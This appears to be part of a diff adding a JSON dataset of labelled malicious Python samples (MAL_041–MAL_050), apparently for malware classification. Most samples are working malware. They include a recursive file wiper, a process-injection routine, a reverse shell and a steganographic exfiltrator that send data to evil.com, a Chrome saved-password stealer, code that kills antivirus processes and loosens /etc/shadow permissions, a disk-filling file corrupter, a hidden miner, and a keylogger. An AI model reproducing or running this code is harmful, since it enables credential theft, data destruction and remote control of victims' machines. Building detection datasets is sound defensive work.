+    "code": "import os\nimport shutil\nimport stat\nimport time\nimport threading\nimport subprocess\nimport hashlib\n\nclass FileWiper:\n    def __init__(self, patterns):\n        self.patterns = patterns\n    \n    def match_pattern(self, filename):\n        for pattern in self.patterns:\n            if pattern in filename:\n                return True\n        return False\n    \n    def overwrite_file(self, filepath):\n        size = os.path.getsize(filepath)\n        with open(filepath, 'r+b') as f:\n            f.write(b'\\x00' * size)\n            f.flush()\n            os.fsync(f.fileno())\n        os.remove(filepath)\n    \n    def delete_directory_contents(self, dir_path):\n        for root, dirs, files in os.walk(dir_path, topdown=False):\n            for name in files:\n                filepath = os.path.join(root, name)\n                if self.match_pattern(name):\n                    try:\n                        self.overwrite_file(filepath)\n                    except:\n                        pass\n            for name in dirs:\n                dirpath = os.path.join(root, name)\n                try:\n                    os.rmdir(dirpath)\n                except:\n                    pass\n    \n    def start_wiping(self, start_path):\n        for root, dirs, files in os.walk(start_path):\n            for file in files:\n                if self.match_pattern(file):\n                    filepath = os.path.join(root, file)\n                    try:\n                        self.overwrite_file(filepath)\n                    except:\n                        pass\n\npatterns = ['.doc', '.pdf', '.xls', '.jpg', '.png', '.txt', '.zip']\nwiper = FileWiper(patterns)\nthreading.Thread(target=wiper.start_wiping, args=('/',)).start()"
+  },
+  {
+    "id": "MAL_042",
+    "category": "process_injection",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import ctypes\nfrom ctypes import wintypes\nimport sys\nimport struct\n\nclass Injector:\n    def __init__(self):\n        self.KERNEL32 = ctypes.windll.kernel32\n        self.NTDLL = ctypes.windll.ntdll\n        \n        # Define constants\n        self.PROCESS_ALL_ACCESS = 0x1F0FFF\n        self.MEM_COMMIT = 0x1000\n        self.MEM_RESERVE = 0x2000\n        self.PAGE_EXECUTE_READWRITE = 0x40\n        \n        # Simple shellcode that creates a file\n        self.shellcode = (\n            b'\\x48\\x31\\xc0'  # xor rax, rax\n            b'\\x48\\xff\\xc0'  # inc rax\n            b'\\x48\\xff\\xc0'  # inc rax again (rax = 2 for CreateFile)\n            b'\\xc3'          # ret\n        )\n    \n    def get_process_by_name(self, process_name):\n        from ctypes import sizeof, c_long, c_int, c_uint, c_char, c_wchar_p, Structure, windll, WinError\n        from ctypes.wintypes import HANDLE, DWORD, BOOL\n        \n        class PROCESSENTRY32(Structure):\n            _fields_ = [\n                ('dwSize', DWORD),\n                ('cntUsage', DWORD),\n                ('th32ProcessID', DWORD),\n                ('th32DefaultHeapID', ctypes.POINTER(DWORD)),\n                ('th32ModuleID', DWORD),\n                ('cntThreads', DWORD),\n                ('th32ParentProcessID', DWORD),\n                ('pcPriClassBase', c_long),\n                ('dwFlags', DWORD),\n                ('szExeFile', c_char * 260)\n            ]\n        \n        snapshot = self.KERNEL32.CreateToolhelp32Snapshot(0x00000002, 0)\n        entry = PROCESSENTRY32()\n        entry.dwSize = sizeof(entry)\n        success = self.KERNEL32.Process32First(snapshot, entry)\n        \n        while success:\n            if entry.szExeFile.lower().decode() == process_name.lower():\n                self.KERNEL32.CloseHandle(snapshot)\n                return entry.th32ProcessID\n            success = self.KERNEL32.Process32Next(snapshot, entry)\n        \n        self.KERNEL32.CloseHandle(snapshot)\n        return None\n    \n    def inject_shellcode(self, pid):\n        h_process = self.KERNEL32.OpenProcess(self.PROCESS_ALL_ACCESS, False, pid)\n        if not h_process:\n            raise Exception('Could not open process')\n        \n        addr = self.KERNEL32.VirtualAllocEx(\n            h_process,\n            0,\n            len(self.shellcode),\n            self.MEM_COMMIT | self.MEM_RESERVE,\n            self.PAGE_EXECUTE_READWRITE\n        )\n        \n        if not addr:\n            raise Exception('Could not allocate memory')\n        \n        written = ctypes.c_int(0)\n        self.KERNEL32.WriteProcessMemory(\n            h_process,\n            addr,\n            self.shellcode,\n            len(self.shellcode),\n            ctypes.byref(written)\n        )\n        \n        thread_id = ctypes.c_ulong(0)\n        self.KERNEL32.CreateRemoteThread(\n            h_process,\n            None,\n            0,\n            addr,\n            None,\n            0,\n            ctypes.byref(thread_id)\n        )\n        \n        print(f'Shellcode injected into process {pid}, thread ID: {thread_id.value}')\n\ninjector = Injector()\ntry:\n    pid = injector.get_process_by_name('notepad.exe')\n    if pid:\n        injector.inject_shellcode(pid)\n    else:\n        print('Target process not found')\nexcept Exception as e:\n    print(f'Injection failed: {e}')"
+  },
+  {
+    "id": "MAL_043",
+    "category": "network_exfiltration",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import socket\nimport threading\nimport os\nimport subprocess\nimport time\nimport base64\n\nclass ReverseShell:\n    def __init__(self, host, port):\n        self.host = host\n        self.port = port\n        self.socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    \n    def execute_command(self, command):\n        try:\n            result = subprocess.check_output(command, shell=True, stderr=subprocess.STDOUT)\n            return result\n        except subprocess.CalledProcessError as e:\n            return e.output\n    \n    def handle_connection(self):\n        self.socket.connect((self.host, self.port))\n        \n        while True:\n            try:\n                command = self.socket.recv(1024).decode()\n                if command.lower() == 'exit':\n                    self.socket.close()\n                    break\n                \n                output = self.execute_command(command)\n                self.socket.send(output)\n            except:\n                self.socket.close()\n                break\n    \n    def start_reverse_shell(self):\n        try:\n            self.handle_connection()\n        except:\n            time.sleep(10)\n            self.start_reverse_shell()  # Reconnect on failure\n\nshell = ReverseShell('evil.com', 4444)\nshell.start_reverse_shell()"
+  },
+  {
+    "id": "MAL_044",
+    "category": "cryptojacking",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import threading\nimport time\nimport hashlib\nimport multiprocessing\nimport os\n\nclass StealthMiner:\n    def __init__(self, target_difficulty='0000'):\n        self.target = target_difficulty\n        self.running = True\n        self.share_count = 0\n        \n    def cpu_intensive_task(self, worker_id, results_queue):\n        nonce = worker_id * 1000000\n        while self.running:\n            data = f'data{nonce}'.encode()\n            hash_result = hashlib.sha256(data).hexdigest()\n            \n            if hash_result.startswith(self.target):\n                results_queue.put(nonce)\n                self.share_count += 1\n            \n            nonce += 1\n            \n            # Throttle to avoid detection\n            if nonce % 10000 == 0:\n                time.sleep(0.01)\n    \n    def start_mining(self):\n        num_workers = multiprocessing.cpu_count()\n        processes = []\n        result_queue = multiprocessing.Queue()\n        \n        for i in range(num_workers):\n            p = multiprocessing.Process(target=self.cpu_intensive_task, args=(i, result_queue))\n            p.start()\n            processes.append(p)\n        \n        # Monitor shares in main thread\n        while self.running:\n            try:\n                found_nonce = result_queue.get(timeout=1)\n                print(f'Share found: {found_nonce}')\n            except:\n                pass\n        \n        for p in processes:\n            p.terminate()\n        \n        for p in processes:\n            p.join()\n    \n    def stop_mining(self):\n        self.running = False\n\nminer = StealthMiner()\nthreading.Thread(target=miner.start_mining).start()\n\ntry:\n    while True:\n        time.sleep(10)\n        print(f'Miner active, shares: {miner.share_count}')\nexcept KeyboardInterrupt:\n    miner.stop_mining()"
+  },
+  {
+    "id": "MAL_045",
+    "category": "credential_theft",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os\nimport sqlite3\nimport shutil\nimport win32crypt\nimport json\nimport base64\nfrom Crypto.Cipher import AES\n\nclass ChromePasswordStealer:\n    def __init__(self):\n        self.chrome_path_local_state = os.path.expandvars(r'%LOCALAPPDATA%\\\\Google\\\\Chrome\\\\User Data\\\\Local State')\n        self.chrome_path = os.path.expandvars(r'%LOCALAPPDATA%\\\\Google\\\\Chrome\\\\User Data')\n    \n    def get_chrome_key(self):\n        try:\n            with open(self.chrome_path_local_state, 'r', encoding='utf-8') as f:\n                local_state = json.load(f)\n            encrypted_key = base64.b64decode(local_state['os_crypt']['encrypted_key'])\n            encrypted_key = encrypted_key[5:]  # Remove DPAPI prefix\n            secret_key = win32crypt.CryptUnprotectData(encrypted_key, None, None, None, 0)[1]\n            return secret_key\n        except:\n            return None\n    \n    def decrypt_password(self, encrypted_password, secret_key):\n        try:\n            # Get the initialization vector\n            iv = encrypted_password[3:15]\n            encrypted_password = encrypted_password[15:]\n            \n            # Decrypt the password\n            cipher = AES.new(secret_key, AES.MODE_GCM, iv)\n            decrypted_password = cipher.decrypt(encrypted_password)\n            return decrypted_password[:-16].decode()  # Remove padding\n        except:\n            try:\n                # Fallback to older method\n                decrypted_password = win32crypt.CryptUnprotectData(encrypted_password, None, None, None, 0)[1]\n                return decrypted_password.decode()\n            except:\n                return ''\n    \n    def steal_passwords(self):\n        secret_key = self.get_chrome_key()\n        if not secret_key:\n            return []\n        \n        login_db_path = os.path.join(self.chrome_path, 'Default', 'Login Data')\n        if not os.path.exists(login_db_path):\n            return []\n        \n        # Copy DB to avoid locking issues\n        temp_db_path = os.path.join(os.environ['TEMP'], 'login_db_copy')\n        shutil.copy2(login_db_path, temp_db_path)\n        \n        conn = sqlite3.connect(temp_db_path)\n        cursor = conn.cursor()\n        cursor.execute('''\n            SELECT origin_url, username_value, password_value\n            FROM logins\n        ''')\n        \n        credentials = []\n        for result in cursor.fetchall():\n            url, username, encrypted_password = result\n            password = self.decrypt_password(encrypted_password, secret_key)\n            credentials.append({\n                'url': url,\n                'username': username,\n                'password': password\n            })\n        \n        conn.close()\n        os.remove(temp_db_path)\n        \n        return credentials\n\nstealer = ChromePasswordStealer()\ncreds = stealer.steal_passwords()\nfor cred in creds:\n    print(f'{cred[\"url\"]} | {cred[\"username\"]} | {cred[\"password\"]}')"
+  },
+  {
+    "id": "MAL_046",
+    "category": "file_system",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import os\nimport time\nimport threading\nimport subprocess\nimport hashlib\n\nclass DiskFiller:\n    def __init__(self, fill_percentage=90):\n        self.fill_percentage = fill_percentage\n        self.running = True\n    \n    def get_disk_usage(self, path='/'):\n        total, used, free = shutil.disk_usage(path)\n        return (used / total) * 100\n    \n    def fill_disk(self):\n        while self.running:\n            current_usage = self.get_disk_usage()\n            if current_usage >= self.fill_percentage:\n                break\n            \n            # Create large temporary files\n            with open(f'/tmp/fill_{time.time()}.tmp', 'wb') as f:\n                # Write 10MB at a time\n                for _ in range(1024):  # 10MB\n                    f.write(b'\\x00' * 10240)\n            \n            time.sleep(1)  # Slow down to avoid system freeze\n    \n    def corrupt_files(self, directory='/home'):\n        for root, dirs, files in os.walk(directory):\n            for file in files:\n                filepath = os.path.join(root, file)\n                try:\n                    if os.path.isfile(filepath) and not os.path.islink(filepath):\n                        with open(filepath, 'r+b') as f:\n                            # Corrupt first few bytes\n                            f.seek(0)\n                            f.write(b'CORRUPTED')\n                except:\n                    pass\n    \n    def start_attack(self):\n        threading.Thread(target=self.fill_disk).start()\n        time.sleep(5)\n        threading.Thread(target=self.corrupt_files).start()\n\nfiller = DiskFiller(fill_percentage=85)\nfiller.start_attack()"
+  },
+  {
+    "id": "MAL_047",
+    "category": "process_manipulation",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import psutil\nimport os\nimport time\nimport threading\nimport subprocess\n\nclass ProcessManipulator:\n    def __init__(self):\n        self.protected_processes = ['explorer.exe', 'svchost.exe', 'lsass.exe', 'winlogon.exe']\n        self.malicious_processes = ['malware.exe', 'backdoor.exe', 'rootkit.exe']\n    \n    def hide_processes(self):\n        while True:\n            for proc in psutil.process_iter(['pid', 'name']):\n                try:\n                    name = proc.info['name'].lower()\n                    if any(mal in name for mal in self.malicious_processes):\n                        # Attempt to hide by manipulating process\n                        # This is a simplified representation\n                        pass\n                except (psutil.NoSuchProcess, psutil.AccessDenied):\n                    pass\n            time.sleep(5)\n    \n    def kill_security_processes(self):\n        security_keywords = ['av', 'defender', 'firewall', 'esensor', 'mbam', 'avg', 'avast']\n        while True:\n            for proc in psutil.process_iter(['pid', 'name']):\n                try:\n                    name = proc.info['name'].lower()\n                    for keyword in security_keywords:\n                        if keyword in name:\n                            proc.kill()\n                            print(f'Killed security process: {name}')\n                except (psutil.NoSuchProcess, psutil.AccessDenied):\n                    pass\n            time.sleep(10)\n    \n    def escalate_privileges(self):\n        try:\n            # Attempt to run with higher privileges\n            subprocess.run(['sudo', 'chmod', '777', '/etc/shadow'], check=False)\n        except:\n            pass\n    \n    def start_all_manipulations(self):\n        threading.Thread(target=self.hide_processes).start()\n        threading.Thread(target=self.kill_security_processes).start()\n        threading.Thread(target=self.escalate_privileges).start()\n\nmanipulator = ProcessManipulator()\nmanipulator.start_all_manipulations()"
+  },
+  {
+    "id": "MAL_048",
+    "category": "network_exfiltration",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import socket\nimport threading\nimport os\nimport subprocess\nimport time\nimport base64\nimport zlib\n\nclass SteganographicExfiltrator:\n    def __init__(self, server_host, server_port, image_path):\n        self.server_host = server_host\n        self.server_port = server_port\n        self.image_path = image_path\n        self.socket = socket.socket(socket.AF_INET, socket.SOCK_STREAM)\n    \n    def compress_and_encode_data(self, data):\n        compressed = zlib.compress(data.encode())\n        encoded = base64.b64encode(compressed).decode()\n        return encoded\n    \n    def embed_data_in_image(self, data):\n        # Read image as binary\n        with open(self.image_path, 'rb') as img:\n            img_data = bytearray(img.read())\n        \n        # Convert data to binary string\n        data_bin = ''.join(format(byte, '08b') for byte in data.encode())\n        \n        # Embed data in LSB of image pixels\n        for i, bit in enumerate(data_bin):\n            if i < len(img_data):\n                img_data[i] = (img_data[i] & 0xFE) | int(bit)\n        \n        # Write modified image\n        stego_path = f'{self.image_path}.stego'\n        with open(stego_path, 'wb') as out_img:\n            out_img.write(img_data)\n        \n        return stego_path\n    \n    def send_stego_image(self, stego_path):\n        self.socket.connect((self.server_host, self.server_port))\n        \n        with open(stego_path, 'rb') as f:\n            while True:\n                chunk = f.read(1024)\n                if not chunk:\n                    break\n                self.socket.send(chunk)\n        \n        self.socket.close()\n        os.remove(stego_path)\n    \n    def exfil_with_steganography(self, data):\n        compressed_data = self.compress_and_encode_data(data)\n        stego_path = self.embed_data_in_image(compressed_data)\n        self.send_stego_image(stego_path)\n\nexfil = SteganographicExfiltrator('evil.com', 9999, '/tmp/image.jpg')\nwith open('/etc/passwd', 'r') as f:\n    sensitive_data = f.read()\nexfil.exfil_with_steganography(sensitive_data)"
+  },
+  {
+    "id": "MAL_049",
+    "category": "cryptojacking",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import threading\nimport time\nimport hashlib\nimport multiprocessing\nimport os\nimport sys\n\nclass AdvancedCryptoMiner:\n    def __init__(self, algorithm='sha256', difficulty='0000'):\n        self.algorithm = algorithm\n        self.difficulty = difficulty\n        self.running = True\n        self.accepted_shares = 0\n        self.rejected_shares = 0\n        self.pool_host = 'pool.example.com'\n        self.wallet = 'miner_wallet_address'\n        \n    def mine_work(self, worker_id, results_queue, start_nonce_offset):\n        nonce = start_nonce_offset + (worker_id * 1000000)\n        \n        while self.running:\n            # Construct work data\n            work_data = f'{self.wallet}{nonce}'.encode()\n            \n            # Apply selected hashing algorithm\n            if self.algorithm == 'sha256':\n                hash_result = hashlib.sha256(work_data).hexdigest()\n            elif self.algorithm == 'md5':\n                hash_result = hashlib.md5(work_data).hexdigest()\n            else:\n                hash_result = hashlib.sha256(work_data).hexdigest()  # default\n            \n            # Check if meets difficulty\n            if hash_result.startswith(self.difficulty):\n                results_queue.put({'nonce': nonce, 'hash': hash_result})\n                self.accepted_shares += 1\n            else:\n                self.rejected_shares += 1\n            \n            nonce += 1\n            \n            # Implement throttling to remain stealthy\n            if nonce % 50000 == 0:\n                time.sleep(0.1)  # Small delay to reduce CPU usage\n    \n    def start_mining(self):\n        num_cores = multiprocessing.cpu_count()\n        processes = []\n        result_queue = multiprocessing.Queue()\n        \n        for i in range(num_cores):\n            p = multiprocessing.Process(\n                target=self.mine_work, \n                args=(i, result_queue, i * 10000000)\n            )\n            p.start()\n            processes.append(p)\n        \n        # Result handling thread\n        threading.Thread(target=self.handle_results, args=(result_queue,)).start()\n        \n        try:\n            while True:\n                time.sleep(60)\n                print(f'Miner stats - Accepted: {self.accepted_shares}, Rejected: {self.rejected_shares}')\n        except KeyboardInterrupt:\n            self.stop_mining()\n            \n        for p in processes:\n            p.terminate()\n        \n        for p in processes:\n            p.join()\n    \n    def handle_results(self, queue):\n        while self.running:\n            try:\n                result = queue.get(timeout=1)\n                print(f'Share submitted: {result[\"nonce\"]}, Hash: {result[\"hash\"]}')\n                # In real scenario, would submit to mining pool here\n            except:\n                pass\n    \n    def stop_mining(self):\n        self.running = False\n\nminer = AdvancedCryptoMiner(algorithm='sha256', difficulty='0000')\nminer.start_mining()"
+  },
+  {
+    "id": "MAL_050",
+    "category": "keylogger",
+    "length_class": "long",
+    "style": "procedural",
+    "code": "import pynput\nimport logging\nimport threading\nimport time\nimport os\nimport subprocess\nimport platform\n\nclass AdvancedKeyLogger:\n    def __init__(self, log_dir='/tmp/', interval=60):\n        self.log_dir = log_dir\n        self.interval = interval\n        self.log_file = os.path.join(log_dir, 'keystrokes.log')\n        self.screenshots_enabled = True\n        \n        # Setup logging\n        logging.basicConfig(\n            filename=self.log_file,\n            level=logging.DEBUG,\n            format='%(asctime)s: %(message)s'\n        )\n    \n    def on_press(self, key):\n        try:\n            logging.info(f'KEY_PRESSED: {key.char}')\n        except AttributeError:\n            logging.info(f'SPECIAL_KEY: {key}')\n    \n    def capture_screenshot(self):\n        if not self.screenshots_enabled:\n            return\n        try:\n            timestamp = int(time.time())\n            screenshot_path = os.path.join(self.log_dir, f'screenshot_{timestamp}.png')\n            \n            if platform.system() == 'Linux':\n                subprocess.run(['gnome-screenshot', '-f', screenshot_path], check=False)\n            elif platform.system() == 'Windows':\n                # Simplified Windows screenshot capture\n                pass\n            \n        except Exception as e:\n            logging.error(f'Screenshot error: {e}')\n    \n    def periodic_tasks(self):\n        while True:\n            self.capture_screenshot()\n            time.sleep(self.interval)\n    \n    def start_logging(self):\n        # Start periodic tasks in background\n        threading.Thread(target=self.periodic_tasks, daemon=True).start()\n        \n        # Start keylogging\n        with pynput.keyboard.Listener(on_press=self.on_press) as listener:\n            listener.join()\n    \n    def exfiltrate_logs(self, server_url):\n        # In a real implementation, would send logs to C&C server\n        pass\n\nlogger = AdvancedKeyLogger(log_dir='/tmp/')\nlogger.start_logging()"
+  }
+]
